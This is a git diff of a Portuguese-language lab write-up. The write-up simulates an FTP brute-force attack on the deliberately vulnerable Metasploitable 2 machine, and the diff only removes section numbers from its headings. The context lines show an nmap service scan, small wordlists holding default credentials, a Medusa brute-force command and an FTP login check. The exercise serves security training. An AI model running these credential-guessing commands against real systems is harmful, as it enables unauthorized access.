@@ -1,5 +1,5 @@
-# 3. FTP – Simulação de força bruta
-## 3.1. Identificação do serviço FTP
+# FTP – Simulação de força bruta
+## Identificação do serviço FTP
 
 **Objetivo:** Identificar se o serviço FTP está ativo na máquina vulnerável Metasploitable 2.
 **Comando utilizado:**
@@ -10,7 +10,7 @@ nmap -sV -p 21,22,80,445,139 ip_metasploitable
 - `-sV`: identifica versões dos serviços.
 - `-p`: especifica as portas que serão verificadas.
 
-## 3.2. Criação das wordlists
+## Criação das wordlists
 Foram criadas listas simples de usuários e senhas para utilização no ambiente controlado.
 
 **Arquivos utilizados:**
@@ -21,7 +21,7 @@ echo -e 'user\nmsfadmin\nadmin\nroot' > users.txt
 echo -e '123456\npassword\nqwerty\nmsfadmin' > pass.txt
 ```
 
-## 3.3. Simulação de autenticação com Medusa
+## Simulação de autenticação com Medusa
 ```bash
 medusa -h ip_metasploitable -U users.txt -P pass.txt -M ftp -t 6
 ```
@@ -30,7 +30,7 @@ medusa -h ip_metasploitable -U users.txt -P pass.txt -M ftp -t 6
 - `-M`: identifica o módulo do serviço.
 - `-t`: configura o número de tarefas simultâneas.
 
-## 3.4. Validação do acesso
+## Validação do acesso
 Após os testes, foi realizada a verificação manual da autenticação no serviço FTP, utilizando as credenciais de laboratório identificadas.
 ```bash
 ftp ip_metasploitable
